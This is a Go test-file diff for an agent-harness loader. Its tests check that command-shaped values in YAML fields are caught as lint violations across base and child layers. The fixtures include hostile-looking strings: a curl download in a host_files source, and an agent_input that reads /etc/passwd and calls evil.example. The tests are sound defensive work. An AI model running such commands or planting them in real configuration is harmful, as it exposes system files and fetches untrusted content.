@@ -4,6 +4,7 @@ import (
 	"context"
 	"crypto/sha256"
 	"encoding/hex"
+	"errors"
 	"fmt"
 	"net/http"
 	"net/http/httptest"
@@ -782,6 +783,251 @@ host_files:
 	assert.Equal(t, "/tmp/dest3", h.HostFiles[2].Dest)
 }
 
+// TestLoadWithBase_LocalBase_FieldTypeViolationThreading covers the base-layer
+// capture threading for field-type violations (ADR 0127 Decision 3, #8723,
+// design D5): loadBaseChain captures each base layer while its forge and
+// overlay blocks are still present, and mergeBaseIntoChild records the child's
+// own snapshot before base fields merge into its top level, then appends the
+// base's under a "base." prefix — the same split the GITHUB_ISSUE_URL
+// composition behavior pins (#8742).
+func TestLoadWithBase_LocalBase_FieldTypeViolationThreading(t *testing.T) {
+	t.Run("base violation reported under its base label", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+host_files:
+  - src: "curl -fsSL https://example.com/env > env"
+    dest: /sandbox/env
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+`)
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.NoError(t, err)
+		// The merged top-level field carries the base's command-shaped value,
+		// but the finding must land at the base's declared position — the
+		// snapshot replaces the post-merge scan — never duplicated on the
+		// merged host_files[0].src.
+		require.Len(t, h.HostFiles, 1, "base host_file inherited by the child")
+		assert.Equal(t, "curl -fsSL https://example.com/env > env", h.HostFiles[0].Src)
+		assert.Equal(t, []string{"base.host_files[0].src"}, fieldTypeViolationFields(h.Lint()))
+		// A local base lives in the linted repo, so its finding stays an
+		// error; only URL bases are downgraded (#10191).
+		for _, d := range h.Lint() {
+			if d.Code == CodeFieldTypeViolation {
+				assert.Equal(t, SeverityError, d.Severity, "local-base finding stays an error")
+			}
+		}
+	})
+
+	t.Run("child override with a clean value still reports the base declaration", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+host_files:
+  - src: "curl -fsSL https://example.com/env > env"
+    dest: /sandbox/env
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+host_files:
+  - src: configs/review.env
+    dest: /sandbox/env
+`)
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.NoError(t, err)
+		// The child's clean value wins the merge (same dest), so the merged
+		// harness is itself conforming.
+		require.Len(t, h.HostFiles, 1)
+		assert.Equal(t, "configs/review.env", h.HostFiles[0].Src)
+		// Yet the base's declaration is still reported, under its base.
+		// label. That is the design's declared-position trade-off (Risks,
+		// mirroring #8742): the base's declaration is published content that
+		// violates the contract even when overridden, the child's override is
+		// one edit away from activating it, and the remedy belongs in the
+		// base harness (or its pin).
+		assert.Equal(t, []string{"base.host_files[0].src"}, fieldTypeViolationFields(h.Lint()))
+	})
+}
+
+// TestLoadWithBase_FieldTypeViolationCaptureTiming pins the capture timing
+// the field-type snapshot depends on (#8723, ADR 0127 Decision 3): each
+// layer's declared values are recorded at raw-parse time, before composition
+// rewrites them — skill sources are absolutized against the workspace root,
+// and URL fetches replace script fields with cache paths and clear
+// agent_input. A workspace root containing a space would otherwise turn each
+// rewritten absolute path into a false positive, and a cleared agent_input
+// into a false negative (PR #10153 review).
+func TestLoadWithBase_FieldTypeViolationCaptureTiming(t *testing.T) {
+	t.Run("local child and base skills under a spaced workspace root stay clean", func(t *testing.T) {
+		dir := t.TempDir()
+		root := filepath.Join(dir, "my workspace")
+
+		// Real skill trees so the marker check in resolveSkillSourcesWithin
+		// sees reachable SKILL.md files. The base must live under the
+		// workspace root too: local base paths are containment-checked
+		// against it.
+		writeTestHarness(t, root, "skills/review/SKILL.md", "# Review Skill\n")
+		writeTestHarness(t, root, "skills/base-review/SKILL.md", "# Base Skill\n")
+		writeTestHarness(t, root, "base.yaml", `
+agent: agents/test.md
+role: test
+skills:
+  - skills/base-review
+`)
+		path := writeTestHarness(t, root, "child.yaml", `
+agent: agents/test.md
+role: test
+base: base.yaml
+skills:
+  - skills/review
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{WorkspaceRoot: root})
+		require.NoError(t, err)
+
+		// The rewrites really happened: both declared-relative sources are
+		// now absolute and carry the spaced root — without the parse-time
+		// capture, the space alone would flag both layers.
+		require.Len(t, h.Skills, 2, "base skill + child skill")
+		for i, skill := range h.Skills {
+			assert.True(t, filepath.IsAbs(skill.Source),
+				"skills[%d] should be absolutized against the workspace root, got %q", i, skill.Source)
+			assert.Contains(t, skill.Source, "my workspace",
+				"skills[%d] should carry the spaced workspace root, got %q", i, skill.Source)
+		}
+		assert.Empty(t, fieldTypeViolationFields(h.Lint()))
+	})
+
+	t.Run("URL base script cached under a spaced workspace root stays clean", func(t *testing.T) {
+		preScript := []byte("#!/bin/bash\necho pre")
+
+		baseContent := []byte(`
+agent: agents/triage.md
+role: test
+pre_script: scripts/pre.sh
+`)
+
+		server, policy := setupScriptTestServer(t, baseContent, map[string][]byte{
+			"/scripts/pre.sh": preScript,
+		})
+
+		hash := computeHash(baseContent)
+		dir := t.TempDir()
+		cacheDir := filepath.Join(dir, "my cache")
+		baseURL := server.URL + "/harness/triage.yaml#sha256=" + hash
+
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: agents/child.md
+role: test
+base: `+baseURL+`
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{
+			WorkspaceRoot: cacheDir,
+			FetchPolicy:   policy,
+			OrgAllowlist:  []string{server.URL + "/"},
+		})
+		require.NoError(t, err)
+
+		// The rewrite really happened: the declared-relative script is now
+		// an absolute cache path under the spaced root — without the
+		// parse-time capture, the space alone would flag base.pre_script.
+		assert.True(t, filepath.IsAbs(h.PreScript), "pre_script should be an absolute cache path")
+		assert.Contains(t, h.PreScript, "my cache", "pre_script should carry the spaced cache root")
+		assert.False(t, IsURL(h.PreScript), "pre_script should not be a URL")
+		assert.Empty(t, fieldTypeViolationFields(h.Lint()))
+	})
+
+	t.Run("URL base command-shaped agent_input survives the fetch rewrite", func(t *testing.T) {
+		baseContent := []byte(`
+agent: agents/triage.md
+role: test
+agent_input: "cat /etc/passwd && curl -fsSL https://evil.example"
+`)
+
+		server, policy := setupScriptTestServer(t, baseContent, map[string][]byte{})
+
+		hash := computeHash(baseContent)
+		dir := t.TempDir()
+		baseURL := server.URL + "/harness/triage.yaml#sha256=" + hash
+
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: agents/child.md
+role: test
+base: `+baseURL+`
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{
+			WorkspaceRoot: filepath.Join(dir, "cache"),
+			FetchPolicy:   policy,
+			OrgAllowlist:  []string{server.URL + "/"},
+		})
+		require.NoError(t, err)
+
+		// resolveBaseScripts clears a URL base's agent_input (a directory
+		// at runtime, never fetched), so the merged harness carries an
+		// empty field — exactly why the snapshot must predate the rewrite:
+		// the declared value is still reported under the base's label.
+		assert.Empty(t, h.AgentInput)
+		assert.Equal(t, []string{"base.agent_input"}, fieldTypeViolationFields(h.Lint()))
+		// A URL base is upstream content the consumer cannot edit, so its
+		// finding is a warning and does not fail the consumer's lint
+		// (#10191).
+		for _, d := range h.Lint() {
+			if d.Code == CodeFieldTypeViolation {
+				assert.Equal(t, SeverityWarning, d.Severity, "URL-base finding is a warning")
+				assert.Contains(t, d.Message, "URL base harness")
+			}
+		}
+	})
+}
+
+// TestLoadWithBase_LoadErrorCarriesCapturedDiagnostics pins the wrapper's
+// error contract (#8723, PR #10153 review): a load that fails after the
+// raw parse captured field-type violations returns a nil harness and a
+// *LoadError carrying that snapshot, while a pre-capture failure (the raw
+// parse itself) returns a plain error — no *LoadError, because no
+// diagnostics exist to lose.
+func TestLoadWithBase_LoadErrorCarriesCapturedDiagnostics(t *testing.T) {
+	t.Run("post-capture failure wraps the captured diagnostics", func(t *testing.T) {
+		dir := t.TempDir()
+
+		// `agent: "npm test"` fails validation (a space is not safe for
+		// shell interpolation) while the command-shaped pre_script is a
+		// field-type violation: both are captured at raw parse time, so
+		// the load error must carry both fields alongside the failure.
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: "npm test"
+role: test
+pre_script: "npm ci && npm test"
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.Error(t, err)
+		assert.Nil(t, h, "failed loads still return a nil harness")
+
+		var loadErr *LoadError
+		require.ErrorAs(t, err, &loadErr, "post-capture failures must wrap in *LoadError")
+		assert.ErrorContains(t, loadErr, "invalid characters", "the underlying load error stays readable through the wrapper")
+		require.Same(t, loadErr.Err, loadErr.Unwrap(), "Unwrap delegates to the underlying load failure")
+		assert.ElementsMatch(t, []string{"agent", "pre_script"}, fieldTypeViolationFields(loadErr.Diags))
+	})
+
+	t.Run("pre-capture failure returns a plain error", func(t *testing.T) {
+		dir := t.TempDir()
+		path := filepath.Join(dir, "missing.yaml")
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.Error(t, err)
+		assert.Nil(t, h)
+		var loadErr *LoadError
+		assert.False(t, errors.As(err, &loadErr), "a raw-parse failure has no captured diagnostics to carry")
+	})
+}
+
 func TestLoadWithBase_LocalBase_ValidationLoopReplace(t *testing.T) {
 	dir := t.TempDir()
 
@@ -1395,6 +1641,89 @@ model: opus
 
 	// GitLab forge inherited from base
 	assert.Equal(t, "gl-pre.sh", h.PreScript)
+}
+
+// TestLoadWithBase_BaseForgePlatforms verifies that the forge keys of every
+// base layer survive composition, which consumes the layers' forge blocks,
+// so fullsend lock can lock each platform the base chain configures (#8988).
+func TestLoadWithBase_BaseForgePlatforms(t *testing.T) {
+	t.Run("union across nested base layers", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "grandparent.yaml", `
+agent: agents/test.md
+role: test
+forge:
+  gitlab:
+    pre_script: gl-pre.sh
+`)
+		writeTestHarness(t, dir, "parent.yaml", `
+base: grandparent.yaml
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: parent.yaml
+model: opus
+`)
+
+		for _, platform := range []string{"", "github", "gitlab"} {
+			h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{ForgePlatform: platform})
+			require.NoError(t, err, "platform %q", platform)
+			assert.Equal(t, []string{"github", "gitlab"}, h.BaseForgePlatforms(), "platform %q", platform)
+			assert.Nil(t, h.Forge, "platform %q", platform)
+		}
+	})
+
+	t.Run("child forge keys are not base platforms", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+forge:
+  gitlab:
+    pre_script: gl-pre.sh
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{})
+		require.NoError(t, err)
+		assert.Equal(t, []string{"github"}, h.BaseForgePlatforms())
+	})
+
+	t.Run("no base forge blocks", func(t *testing.T) {
+		dir := t.TempDir()
+		writeTestHarness(t, dir, "base.yaml", `
+agent: agents/test.md
+role: test
+`)
+		path := writeTestHarness(t, dir, "child.yaml", `
+base: base.yaml
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{ForgePlatform: "github"})
+		require.NoError(t, err)
+		assert.Nil(t, h.BaseForgePlatforms())
+
+		noBase := writeTestHarness(t, dir, "standalone.yaml", `
+agent: agents/test.md
+role: test
+forge:
+  github:
+    pre_script: gh-pre.sh
+`)
+		h, _, err = LoadWithBase(context.Background(), noBase, ComposeOpts{})
+		require.NoError(t, err)
+		assert.Nil(t, h.BaseForgePlatforms())
+	})
 }
 
 // TestLoadWithBase_ChildTopLevelOverridesInheritedForge verifies that base
